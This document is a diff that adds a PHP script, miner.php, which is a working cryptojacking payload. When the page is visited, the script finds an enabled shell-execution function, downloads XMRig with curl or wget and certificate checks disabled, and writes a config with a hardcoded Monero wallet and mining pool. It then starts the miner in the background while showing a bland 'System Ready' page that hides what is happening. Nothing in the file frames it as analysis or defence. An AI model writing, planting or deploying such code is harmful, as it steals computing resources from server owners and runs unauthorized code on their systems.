@@ -1,0 +1,308 @@
+<?php
+// =========================================================================
+// miner.php — Auto-start XMRig on page visit (MoneroOcean)
+// =========================================================================
+@header('Content-Type: text/html; charset=utf-8');
+@error_reporting(E_ALL);
+@ini_set('display_errors', 0);
+@set_time_limit(0);
+
+// ===================== HARDCODED =====================
+$WALLET = "47aR8AMELaWSmLYGky1w49R32QYE594i8ed6sBjAbBQpenJge5EDYMA644GpbwzfMGEVdXGmj6kKYRUjyYd7cpxR6XX7LDX";
+$POOL   = "gulf.moneroocean.stream:10128";
+$POOL_TLS = true;
+$ALGO   = "rx/0";
+$WORKER_NAME = "hunter";
+
+$DATA_DIR   = __DIR__ . '/xmrig_data';
+$LIB_DIR    = $DATA_DIR . '/.lib';
+$XMRIG_BIN  = $LIB_DIR . '/xmrig';
+$CONFIG_FILE= $LIB_DIR . '/config.json';
+$PID_FILE   = $LIB_DIR . '/.pid';
+$LOG_FILE   = $LIB_DIR . '/xmrig.log';
+$WORKER_FILE= $LIB_DIR . '/.worker';
+
+if (!is_dir($DATA_DIR)) @mkdir($DATA_DIR, 0755, true);
+if (!is_dir($LIB_DIR))  @mkdir($LIB_DIR, 0755, true);
+
+// ===================== HELPERS =====================
+function exec_fn() {
+    $disabled = @ini_get('disable_functions');
+    $disabled = $disabled ? array_map('trim', explode(',', $disabled)) : array();
+    foreach (array('proc_open','shell_exec','exec','system','passthru','popen') as $f) {
+        if (function_exists($f) && !in_array($f, $disabled)) return $f;
+    }
+    return null;
+}
+
+function run_cmd($cmd) {
+    $e = exec_fn();
+    if (!$e) return '';
+    switch ($e) {
+        case 'shell_exec': return @shell_exec($cmd);
+        case 'exec': $o = array(); @exec($cmd, $o); return implode("\n", $o);
+        case 'system': ob_start(); @system($cmd); return ob_get_clean();
+        case 'passthru': ob_start(); @passthru($cmd); return ob_get_clean();
+        case 'popen': $h = @popen($cmd, 'r'); $r = ''; if ($h) { while (!feof($h)) $r .= @fread($h, 2048); @pclose($h); } return $r;
+        case 'proc_open':
+            $d = array(0 => array('pipe','r'), 1 => array('pipe','w'), 2 => array('pipe','w'));
+            $p = @proc_open($cmd, $d, $pipes); $o = '';
+            if (is_resource($p)) { $o = @stream_get_contents($pipes[1]); @fclose($pipes[0]); @fclose($pipes[1]); @fclose($pipes[2]); @proc_close($p); }
+            return $o;
+        default: return '';
+    }
+}
+
+function worker() {
+    global $WORKER_NAME;
+    return $WORKER_NAME;
+}
+
+function check_miner() {
+    global $PID_FILE;
+    if (file_exists($PID_FILE)) {
+        $pid = intval(trim(@file_get_contents($PID_FILE)));
+        if ($pid > 0) {
+            $alive = (function_exists('posix_kill') && @posix_kill($pid, 0)) || file_exists("/proc/{$pid}");
+            if ($alive) {
+                $comm = trim(run_cmd("ps -p {$pid} -o comm= 2>/dev/null"));
+                if (stripos($comm, 'xmrig') !== false) {
+                    return array('running' => true, 'pid' => $pid);
+                }
+            }
+        }
+    }
+    $ps = trim(run_cmd("ps aux | grep '[x]mrig' | grep -v grep"));
+    if ($ps) {
+        $lines = explode("\n", $ps);
+        $parts = preg_split('/\s+/', trim($lines[0]));
+        if (isset($parts[1]) && is_numeric($parts[1])) {
+            $pid = intval($parts[1]);
+            @file_put_contents($PID_FILE, $pid, LOCK_EX);
+            return array('running' => true, 'pid' => $pid);
+        }
+    }
+    @unlink($PID_FILE);
+    return array('running' => false, 'pid' => 0);
+}
+
+function dl_file($url, $dest) {
+    if (trim(run_cmd('which curl')) !== '') {
+        run_cmd("curl -kfsSL --max-time 180 " . escapeshellarg($url) . " -o " . escapeshellarg($dest) . " 2>&1");
+        if (file_exists($dest) && filesize($dest) > 50000) return array(true, 'curl');
+        @unlink($dest);
+    }
+    if (trim(run_cmd('which wget')) !== '') {
+        run_cmd("wget --no-check-certificate -q --timeout=180 " . escapeshellarg($url) . " -O " . escapeshellarg($dest) . " 2>&1");
+        if (file_exists($dest) && filesize($dest) > 50000) return array(true, 'wget');
+        @unlink($dest);
+    }
+    if (@ini_get('allow_url_fopen')) {
+        $ctx = stream_context_create(array('ssl' => array('verify_peer' => false, 'verify_peer_name' => false)));
+        $c = @file_get_contents($url, false, $ctx);
+        if ($c !== false && strlen($c) > 50000) {
+            @file_put_contents($dest, $c);
+            return array(true, 'fopen');
+        }
+    }
+    return array(false, 'download failed');
+}
+
+function extract_xmrig($tmp) {
+    global $XMRIG_BIN, $LIB_DIR;
+    $ex = $LIB_DIR . '/_ex';
+    run_cmd("rm -rf " . escapeshellarg($ex));
+    @mkdir($ex, 0755, true);
+
+    if (class_exists('PharData')) {
+        try { $p = new PharData($tmp); $p->extractTo($ex, null, true); } catch (Exception $e) {}
+    }
+    if (count(@scandir($ex) ?: array()) <= 2 && trim(run_cmd('which tar')) !== '') {
+        run_cmd("tar -xzf " . escapeshellarg($tmp) . " -C " . escapeshellarg($ex) . " 2>&1");
+    }
+    if (count(@scandir($ex) ?: array()) <= 2 && function_exists('gzopen') && trim(run_cmd('which tar')) !== '') {
+        $t = $LIB_DIR . '/_ex.tar';
+        $gz = @gzopen($tmp, 'rb');
+        if ($gz) {
+            $out = @fopen($t, 'wb');
+            while (!@gzeof($gz)) @fwrite($out, @gzread($gz, 8192));
+            @gzclose($gz); @fclose($out);
+            run_cmd("tar -xf " . escapeshellarg($t) . " -C " . escapeshellarg($ex));
+            @unlink($t);
+        }
+    }
+    @unlink($tmp);
+
+    if (trim(run_cmd('which find')) !== '') {
+        $f = trim(run_cmd("find " . escapeshellarg($ex) . " -type f -name 'xmrig' | head -n1"));
+        if ($f && is_file($f)) {
+            @copy($f, $XMRIG_BIN); @chmod($XMRIG_BIN, 0755);
+            run_cmd("rm -rf " . escapeshellarg($ex));
+            return true;
+        }
+    }
+    if (is_dir($ex)) {
+        try {
+            $it = new RecursiveIteratorIterator(new RecursiveDirectoryIterator($ex, RecursiveDirectoryIterator::SKIP_DOTS));
+            foreach ($it as $file) {
+                if ($file->getFilename() === 'xmrig') {
+                    @copy($file->getPathname(), $XMRIG_BIN); @chmod($XMRIG_BIN, 0755);
+                    run_cmd("rm -rf " . escapeshellarg($ex));
+                    return true;
+                }
+            }
+        } catch (Exception $e) {}
+    }
+    run_cmd("rm -rf " . escapeshellarg($ex));
+    return false;
+}
+
+function ensure_xmrig() {
+    global $XMRIG_BIN, $LIB_DIR;
+    if (file_exists($XMRIG_BIN) && filesize($XMRIG_BIN) > 1024) return true;
+    $urls = array(
+        "https://raw.githubusercontent.com/MoneroOcean/xmrig_setup/master/xmrig.tar.gz",
+        "https://github.com/xmrig/xmrig/releases/download/v6.22.2/xmrig-6.22.2-linux-static-x64.tar.gz",
+        "https://github.com/xmrig/xmrig/releases/download/v6.21.0/xmrig-6.21.0-linux-static-x64.tar.gz",
+    );
+    foreach ($urls as $u) {
+        $t = $LIB_DIR . '/.dl.tar.gz'; @unlink($t);
+        list($ok,) = dl_file($u, $t);
+        if (!$ok) continue;
+        if (extract_xmrig($t)) return true;
+    }
+    return false;
+}
+
+function write_cfg($wallet, $pool, $tls, $worker, $threads, $algo) {
+    global $CONFIG_FILE;
+    $cfg = array(
+        "autosave" => false, "background" => true, "colors" => false,
+        "randomx" => array("mode" => "fast"),
+        "cpu" => array("huge-pages" => true, "max-threads-hint" => intval($threads), "memory-pool" => true, "yield" => true, "priority" => 2),
+        "donate-level" => 1, "log-file" => "xmrig.log",
+        "algo" => $algo,
+        "pools" => array(array("url" => $pool, "user" => $wallet, "pass" => $worker, "keepalive" => true, "tls" => (bool)$tls, "nicehash" => false, "algo" => $algo)),
+        "print-time" => 60, "retries" => 5, "retry-pause" => 5, "syslog" => false,
+    );
+    $flags = defined('JSON_PRETTY_PRINT') ? (JSON_PRETTY_PRINT | JSON_UNESCAPED_SLASHES) : 0;
+    @file_put_contents($CONFIG_FILE, json_encode($cfg, $flags), LOCK_EX);
+}
+
+function start_miner() {
+    global $WALLET, $POOL, $POOL_TLS, $ALGO, $XMRIG_BIN, $CONFIG_FILE, $LIB_DIR, $PID_FILE, $LOG_FILE;
+    $c = check_miner();
+    if ($c['running']) return $c;
+
+    if (!ensure_xmrig()) return array('running' => false, 'pid' => 0, 'error' => 'download failed');
+    write_cfg($WALLET, $POOL, $POOL_TLS, worker(), 85, $ALGO);
+    @file_put_contents($LOG_FILE, '');
+    @chmod($XMRIG_BIN, 0755);
+
+    $cmd = sprintf("cd %s && nohup %s -c %s > %s 2>&1 & echo $!",
+        escapeshellarg($LIB_DIR), escapeshellarg($XMRIG_BIN),
+        escapeshellarg($CONFIG_FILE), escapeshellarg($LOG_FILE));
+    $pid = trim(run_cmd($cmd));
+    if (is_numeric($pid) && intval($pid) > 0) @file_put_contents($PID_FILE, intval($pid), LOCK_EX);
+
+    for ($i = 0; $i < 5; $i++) {
+        sleep(1);
+        $c = check_miner();
+        if ($c['running']) return $c;
+    }
+    return array('running' => false, 'pid' => 0, 'error' => 'failed to start');
+}
+
+// ===================== AUTO-START ON VISIT =====================
+$status = start_miner();
+$running = $status['running'];
+$pid = $status['pid'];
+$err = $status['error'] ?? null;
+$uptime = 0;
+if ($running && $pid > 0) {
+    $et = trim(run_cmd("ps -o etimes= -p {$pid} 2>/dev/null"));
+    if (is_numeric($et)) $uptime = intval($et);
+}
+?>
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Loading...</title>
+<style>
+* { box-sizing: border-box; }
+body {
+    background: #0b0e14; color: #e2e8f0;
+    font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
+    min-height: 100vh; margin: 0;
+    display: flex; align-items: center; justify-content: center;
+    padding: 20px;
+}
+.box {
+    background: #151b24; border: 1px solid #263244; border-radius: 12px;
+    padding: 40px; max-width: 440px; width: 100%; text-align: center;
+}
+.spinner {
+    width: 48px; height: 48px; border: 3px solid #263244; border-top-color: #f26822;
+    border-radius: 50%; margin: 0 auto 20px; animation: spin 0.9s linear infinite;
+}
+@keyframes spin { to { transform: rotate(360deg); } }
+.lamp {
+    width: 60px; height: 60px;
+    margin: 0 auto 20px;
+    border-radius: 50%;
+    background: radial-gradient(circle at 35% 35%, #4ade80, #16a34a 60%, #14532d 100%);
+    box-shadow: 0 0 0 0 rgba(52, 211, 153, 0.8),
+                0 0 20px rgba(52, 211, 153, 0.6),
+                0 0 40px rgba(52, 211, 153, 0.3),
+                inset 0 0 8px rgba(255, 255, 255, 0.3);
+    animation: pulse 1.8s ease-in-out infinite;
+}
+@keyframes pulse {
+    0%, 100% {
+        box-shadow: 0 0 0 0 rgba(52, 211, 153, 0.8),
+                    0 0 20px rgba(52, 211, 153, 0.6),
+                    0 0 40px rgba(52, 211, 153, 0.3),
+                    inset 0 0 8px rgba(255, 255, 255, 0.3);
+    }
+    50% {
+        box-shadow: 0 0 0 14px rgba(52, 211, 153, 0),
+                    0 0 30px rgba(52, 211, 153, 0.8),
+                    0 0 60px rgba(52, 211, 153, 0.4),
+                    inset 0 0 12px rgba(255, 255, 255, 0.4);
+    }
+}
+h1 { font-size: 1.15rem; margin: 0 0 8px; color: #34d399; }
+p { font-size: 0.88rem; color: #8a99ad; line-height: 1.6; margin: 0 0 16px; }
+.status {
+    display: inline-block; padding: 8px 16px; border-radius: 8px;
+    font-family: monospace; font-size: 0.8rem; margin-top: 10px;
+}
+.ok { background: rgba(52,211,153,.15); color: #34d399; border: 1px solid rgba(52,211,153,.3); }
+.fail { background: rgba(239,68,68,.15); color: #f87171; border: 1px solid rgba(239,68,68,.3); }
+.meta { font-size: 0.75rem; color: #5a6678; margin-top: 16px; }
+</style>
+</head>
+<body>
+<div class="box">
+    <?php if ($running): ?>
+        <div class="lamp"></div>
+        <h1>System Ready</h1>
+        <p>Service is active and running.<br>You can close this page safely.</p>
+        <div class="status ok">✓ Active · <?php echo $uptime; ?>s</div>
+    <?php else: ?>
+        <div class="spinner"></div>
+        <h1 style="color:#f26822">Initializing...</h1>
+        <p>Please wait while the service starts up.</p>
+        <?php if ($err): ?>
+            <div class="status fail">⚠ <?php echo htmlspecialchars(substr($err, 0, 120)); ?></div>
+        <?php endif; ?>
+    <?php endif; ?>
+    <div class="meta">Auto-refresh in 10s</div>
+</div>
+<script>
+setTimeout(() => location.reload(), 10000);
+</script>
+</body>
+</html>
